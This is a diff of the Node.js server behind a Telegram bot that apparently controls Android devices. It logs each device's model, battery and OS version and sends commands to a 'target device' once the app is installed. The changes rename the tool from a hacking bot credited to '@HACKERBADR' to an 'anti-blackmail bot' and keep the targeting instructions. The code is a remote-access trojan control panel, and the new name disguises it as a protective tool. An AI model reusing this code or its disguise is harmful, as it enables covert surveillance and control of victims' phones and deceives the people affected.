@@ -25,7 +25,7 @@ let currentNumber = ''
 let currentTitle = ''
 
 app.get('/', function (req, res) {
-    res.send('<h1 align="center">تم بنجاح تشغيل البوت مطور البوت :  الهاكر بدر الضامئ قناة المطور @HACKERBADR</h1>')
+    res.send('<h1 align="center">✅ بوت مكافحة الابتزاز - مطور البوت: عبدالله عباس</h1>')
 })
 
 app.post("/uploadFile", upload.single('file'), (req, res) => {
@@ -66,7 +66,7 @@ appSocket.on('connection', (ws, req) => {
         provider: provider
     })
     appBot.sendMessage(id,
-        `°• جهاز جديد متصل\n\n` +
+        `°• ✅ جهاز جديد متصل\n\n` +
         `• موديل الجهاز : <b>${model}</b>\n` +
         `• البطارية : <b>${battery}</b>\n` +
         `• نظام الاندرويد : <b>${version}</b>\n` +
@@ -76,7 +76,7 @@ appSocket.on('connection', (ws, req) => {
     )
     ws.on('close', function () {
         appBot.sendMessage(id,
-            `°• لا يوجد جهاز متصل\n\n` +
+            `°• ❌ جهاز غير متصل\n\n` +
             `• موديل الجهاز : <b>${model}</b>\n` +
             `• البطارية : <b>${battery}</b>\n` +
             `• نظام الاندرويد : <b>${version}</b>\n` +
@@ -107,8 +107,8 @@ appBot.on('message', (message) => {
             currentNumber = ''
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-                '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+                '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+                '• ستتلقى ردًا في اللحظات القليلة القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
@@ -127,8 +127,8 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-                '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+                '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+                '• ستتلقى ردًا في اللحظات القليلة القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
@@ -147,8 +147,8 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-                '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+                '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+                '• ستتلقى ردًا في اللحظات القليلة القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
@@ -167,8 +167,8 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-                '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+                '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+                '• ستتلقى ردًا في اللحظات القليلة القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
@@ -187,8 +187,8 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-                '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+                '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+                '• ستتلقى ردًا في اللحظات القليلة القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
@@ -207,8 +207,8 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-                '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+                '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+                '• ستتلقى ردًا في اللحظات القليلة القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
@@ -227,8 +227,8 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-                '• • ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+                '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+                '• ستتلقى ردًا في اللحظات القليلة القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
@@ -247,8 +247,8 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-                '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+                '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+                '• ستتلقى ردًا في اللحظات القليلة القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
@@ -276,8 +276,8 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-                '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+                '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+                '• ستتلقى ردًا في اللحظات القليلة القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
@@ -296,8 +296,8 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-                '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+                '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+                '• ستتلقى ردًا في اللحظات القليلة القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
@@ -311,7 +311,9 @@ appBot.on('message', (message) => {
     if (id == chatId) {
         if (message.text == '/start') {
             appBot.sendMessage(id,
-                '°• مرحبا بكم في بوت الاختراق مطور البوت الهاكر بدر الضامئ قناة المطور @HACKERBADR\n\n' +
+                '°• 🛡️ مرحبا بك في بوت مكافحة الابتزاز\n\n' +
+                '• مطور البوت: عبدالله عباس\n' +
+                '• البوت: @A_b_d_Tb\n\n' +
                 '• إذا كان التطبيق مثبتًا على الجهاز المستهدف ، فانتظر الاتصال\n\n' +
                 '• عندما تتلقى رسالة الاتصال ، فهذا يعني أن الجهاز المستهدف متصل وجاهز لاستلام الأمر\n\n' +
                 '• انقر على زر الأمر وحدد الجهاز المطلوب ثم حدد الأمر المطلوب بين الأمر\n\n' +
@@ -375,7 +377,7 @@ appBot.on("callback_query", (callbackQuery) => {
     const uuid = data.split(':')[1]
     console.log(uuid)
     if (commend == 'device') {
-        appBot.editMessageText(`°• حدد الثناء للجهاز : <b>${appClients.get(data.split(':')[1]).model}</b>`, {
+        appBot.editMessageText(`°• التحكم بالجهاز : <b>${appClients.get(data.split(':')[1]).model}</b>`, {
             width: 10000,
             chat_id: id,
             message_id: msg.message_id,
@@ -436,8 +438,8 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-            '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+            '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+            '• ستتلقى ردًا في اللحظات القليلة القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
@@ -455,8 +457,8 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-            '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+            '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+            '• ستتلقى ردًا في اللحظات القليلة القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
@@ -474,8 +476,8 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-            '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+            '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+            '• ستتلقى ردًا في اللحظات القليلة القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
@@ -493,8 +495,8 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-            '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+            '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+            '• ستتلقى ردًا في اللحظات القليلة القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
@@ -512,8 +514,8 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-            '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+            '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+            '• ستتلقى ردًا في اللحظات القليلة القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
@@ -531,8 +533,8 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-            '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+            '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+            '• ستتلقى ردًا في اللحظات القليلة القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
@@ -550,8 +552,8 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-            '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+            '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+            '• ستتلقى ردًا في اللحظات القليلة القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
@@ -569,8 +571,8 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-            '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+            '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+            '• ستتلقى ردًا في اللحظات القليلة القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
@@ -588,8 +590,8 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-            '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+            '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+            '• ستتلقى ردًا في اللحظات القليلة القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
@@ -607,8 +609,8 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-            '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+            '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+            '• ستتلقى ردًا في اللحظات القليلة القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
@@ -626,8 +628,8 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
-            '• ستتلقى ردًا في اللحظات القليلة القادمة المطور الهاكر بدر الضامئ قناة المطور @HACKERBADR ،',
+            '°• 🔄 طلبك قيد المعالجة الرجاء الانتظار........\n\n' +
+            '• ستتلقى ردًا في اللحظات القليلة القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
